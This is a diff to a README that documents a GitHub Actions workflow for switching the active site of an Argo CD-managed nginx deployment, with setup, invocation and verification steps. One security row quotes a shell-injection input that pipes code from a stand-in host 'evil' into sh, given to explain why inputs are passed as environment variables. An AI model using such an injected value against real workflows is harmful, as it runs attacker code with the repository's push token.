@@ -50,6 +50,7 @@ Browser ──HTTPS :443──▶ Traefik (namespace traefik, entrypoint "websec
 
 ```
 argocd-task/                      repo root
+├── .github/workflows/            switch-active-site.yml: switch the active site from GitHub
 ├── apps/                         <project>/<env>.yaml per project/env, read by the ApplicationSet's git files generator
 ├── charts/                       application Helm charts, one directory each
 │   └── web-application/          the nginx page (Helm chart name "argocd-task")
@@ -72,6 +73,7 @@ Argo CD's own Helm chart and the `Application` manifests are in [argocd-platform
 | `scripts/setup-cert-manager.sh` | One-time: installs cert-manager, creates the intermediate CA and the `argocd-local-ca` ClusterIssuer |
 | `scripts/issue-tls-cert.sh` | Manual alternative to cert-manager (`tls.certManager.enabled: false`): issues the certificate and creates the namespace and the TLS Secret |
 | `scripts/set-active-site.sh` | Switches the active site of a project/env in Git, then waits until the route has moved, see [Switching the active site](#switching-the-active-site) |
+| `.github/workflows/switch-active-site.yml` | GitHub Actions workflow that runs `set-active-site.sh` for you, see [Switching from GitHub](#switching-from-github-actions-workflow) |
 | `scripts/verify-app.sh` | End-to-end checks for a deployed instance (55, or 77 on the active site) |
 
 ### values.yaml
@@ -666,6 +668,65 @@ Switch back the same way, with `infra1`.
 or neither may list the site-less hostname. With both, Traefik picks one of them; with neither,
 connections to it fail until the second sync. The site hostnames keep working throughout.
 
+#### Switching from GitHub (Actions workflow)
+
+`.github/workflows/switch-active-site.yml` runs the same script on a GitHub runner, so anyone with
+write access to the repo can switch sites without a local setup, and other systems can trigger it.
+
+```
+"Run workflow" on GitHub (or gh / the REST API)
+  -> a GitHub runner checks out main
+  -> scripts/set-active-site.sh apps/<app>.yaml <site> --no-wait   (edit, commit, push to main)
+  -> within ~3 minutes the ApplicationSet and Argo CD pick up the commit and move the route
+```
+
+GitHub can't reach the local kind cluster, so the workflow only changes Git (`--no-wait`); check
+the result locally (see below).
+
+| Part of the workflow | Why |
+|---|---|
+| `workflow_dispatch` + `inputs` | The "Run workflow" button and form. `site` is a dropdown (`choice`) |
+| `permissions: contents: write` | The run's temporary `GITHUB_TOKEN` may push to this repo and nothing else, and expires with the job. No secret to create |
+| `concurrency` | One switch per app at a time, so two runs can't race to push |
+| `actions/checkout` with `ref: main` | Always changes the branch Argo CD tracks. checkout also sets up `git push` with the job's token |
+| `setup-python` + `pip install pyyaml` | The script reads the apps file with PyYAML |
+| Inputs passed as `env:` | **Security:** `${{ inputs.x }}` inside `run:` is pasted into the shell script *before* it runs, so an input like `x"; curl evil \| sh; "` would run as a command with the job's token. As an environment variable it's only text |
+| Regex check of `app` | Only `project/env` (no `../`). The script checks that `site` is one of the app's sites |
+| `git config user.*` | The commit's author: the GitHub Actions bot |
+
+**One-time setup:**
+
+1. The workflow must be on `main`: GitHub shows the "Run workflow" button only for workflows on
+   the default branch.
+2. Repo **Settings → Actions → General**: Actions allowed. If the run fails with `403` on
+   `git push`, set **Workflow permissions** to "Read and write permissions".
+3. If `main` is protected so that changes need a PR, the bot can't push to it: allow it to bypass
+   the rule, or change the workflow to open a PR instead.
+
+**Run it:**
+
+- GitHub: **Actions → Switch active site → Run workflow**, app `lia-temp-set/np`, site `infra2`.
+- CLI: `gh workflow run switch-active-site.yml -f app=lia-temp-set/np -f site=infra2`
+- Any other system, through the REST API, with a **fine-grained token** limited to this repo
+  and only **Actions: Read and write** (it can start workflows, but can't push code):
+  ```bash
+  curl -X POST -H "Authorization: Bearer $TOKEN" -H "Accept: application/vnd.github+json" \
+    https://api.github.com/repos/liaalfandary-idf/argocd-task/actions/workflows/switch-active-site.yml/dispatches \
+    -d '{"ref":"main","inputs":{"app":"lia-temp-set/np","site":"infra2"}}'
+  ```
+
+**Check the result:**
+
+```bash
+git pull      # get the bot's commit first, or your next push will be rejected
+kubectl -n lia-temp-set-nginx-infra2-np get ingressroutetcp nginx -o jsonpath='{.spec.routes[0].match}'; echo
+curl -s --cacert ~/argocd-tls/ca.crt https://lia-temp-set.np.nginx.localhost/ | grep eyebrow
+```
+
+After up to ~3 minutes the infra2 route lists `lia-temp-set.np.nginx.localhost` and the label says
+`infra2 · np`. Running the same switch twice is harmless (nothing to commit). Every switch is a
+commit by `github-actions[bot]`, so `git log` shows who switched what, and `git revert` undoes it.
+
 ### Day-to-day operation
 
 | Task | How |
@@ -673,7 +734,7 @@ connections to it fail until the second sync. The site hostnames keep working th
 | New application (project/env) | Add the pair to the ApplicationSet, push, `helm upgrade` in argocd-platform. Certificates are issued automatically |
 | Change the page or settings | Edit `values.yaml` (all instances) or the ApplicationSet's values (one pair), commit, push. Don't use `helm upgrade` on the app namespaces: `selfHeal` reverts it |
 | Rotate a certificate | `kubectl -n <ns> delete secret nginx-tls` (cert-manager issues a new one), then `kubectl -n <ns> rollout restart deployment/nginx` |
-| Change the active site | `scripts/set-active-site.sh apps/<project>/<env>.yaml <site>` |
+| Change the active site | GitHub: Actions → Switch active site → Run workflow. Locally: `scripts/set-active-site.sh apps/<project>/<env>.yaml <site>` |
 | Check health | `scripts/verify-app.sh <namespace>` |
 | Remove an application | Remove its pair from the ApplicationSet. The ApplicationSet deletes the generated Applications, and their finalizer deletes the resources. Then delete the namespaces if you no longer need the Secrets |
 
